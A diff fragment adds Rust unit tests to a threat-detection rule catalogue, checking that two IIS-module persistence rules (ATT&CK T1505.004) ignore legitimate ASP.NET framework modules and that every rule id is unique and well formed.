+            assert!(hit.contains(&"H1029") && !hit.contains(&"H1028"), "{own}: {hit:?}");
+        }
+        for framework in [
+            "System.Web.Security.FormsAuthenticationModule",
+            "System.ServiceModel.Activation.HttpModule, System.ServiceModel.Activation, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
+            "Microsoft.AspNet.SessionState.SessionStateModuleAsync, Microsoft.AspNet.SessionState.SessionStateModule",
+        ] {
+            let hit = ids(IIS, framework);
+            assert!(!hit.contains(&"H1029") && !hit.contains(&"H1028"), "{framework}: {hit:?}");
+        }
+        for id in ["H1028", "H1029"] {
+            let rule = by_id(id).unwrap();
+            assert_eq!((rule.level, rule.attack), (Level::Medium, "T1505.004"), "{id}");
+        }
+        // only rows of IIS
+        let service = ids("windows:persistence:windows_service", r"C:\Windows\System32\inetsrv\cache64.dll");
+        assert!(!service.contains(&"H1028") && !service.contains(&"H1029"), "{service:?}");
+    }
+
+    /// Every rule of the catalogue, the later ones too, has one id of its own.
+    #[test]
+    fn every_rule_of_the_catalogue_has_its_own_id() {
+        let every = all();
+        let mut seen = std::collections::HashSet::new();
+        for r in &every {
+            assert!(seen.insert(r.id), "duplicate {}", r.id);
+            assert!(r.id.len() == 5 && (r.id.starts_with("H1") || r.id.starts_with("H2") || r.id.starts_with("H3")), "{}", r.id);
+            assert!(r.attack.starts_with('T') && !r.title.is_empty(), "{}", r.id);
+        }
+        assert_eq!(every.len(), RULES.len() + LATER.len());
+        assert_eq!(every.iter().filter(|r| r.id.starts_with("H1")).map(|r| r.id).max(), Some("H1029"));
     }
 }
